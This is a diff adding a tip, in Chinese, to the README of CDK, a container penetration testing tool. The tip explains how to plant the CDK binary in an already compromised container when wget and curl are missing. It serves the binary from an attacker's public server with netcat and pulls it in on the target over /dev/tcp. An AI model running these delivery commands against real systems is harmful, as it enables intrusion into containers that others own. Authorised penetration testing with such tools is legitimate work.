@@ -21,6 +21,21 @@ CDK是一款为容器环境定制的渗透测试工具，在已攻陷的容器�
 
 https://github.com/cdk-team/CDK/releases/
 
+#### 技巧：在真实渗透中如何通过漏洞exploit向容器中投递CDK
+
+如果你的漏洞利用过程允许上传文件，即可直接植入CDK。  
+如果你可以在目标容器中执行命令(RCE)，但容器中没有`wget`或`curl`命令，可以参考下面方法植入：  
+  
+1. 将CDK下载到你的公网服务器，监听端口：
+```
+nc -lvp 999 < cdk
+```
+2. 在已攻入的目标容器中执行：
+```
+cat < /dev/tcp/(你的IP)/(端口) > cdk
+chmod a+x cdk
+```
+
 ## 使用方法
 ```
 Container DucK
